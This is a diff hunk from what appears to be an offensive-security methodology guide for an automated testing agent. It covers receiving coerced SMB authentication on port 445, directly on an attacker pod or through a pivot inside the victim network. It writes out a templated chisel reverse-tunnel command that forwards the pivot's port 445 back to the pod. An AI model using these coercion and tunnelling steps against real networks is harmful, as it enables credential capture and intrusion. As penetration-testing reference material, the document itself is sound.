@@ -37,8 +37,8 @@ commands below is the address the victim dials:
 - **SMB never does**: a UNC path and every coercion in SMB mode dial **445/tcp** (Windows Server
   2025-era alternative SMB ports apply only to a mapping you make yourself). Where the victim reaches the pod directly, book 445 with
   `listener_request(port=445)` and let the receiver bind it on the pod. Where it cannot, or another
-  row holds 445 (it is theirs until their work is done, and SMB has no other port), receive SMB
-  through a pivot inside the network or hand back: the pivot binds its 445 and
+  row holds 445 (SMB has no other port), receive SMB through a pivot inside the network or wait for
+  the port with `waiting_for="port"` (core §7): the pivot binds its 445 and
   forwards it to a booked port where the receiver listens on loopback
   (`skill_ref('internal-methodology', 'pivot-capture-transfer')`, *Inbound Capture Through a
   Pivot*, e.g. `chisel client <POD_IP>:<LISTENER_PORT> 0.0.0.0:445:127.0.0.1:<SMB_PORT>`), and the
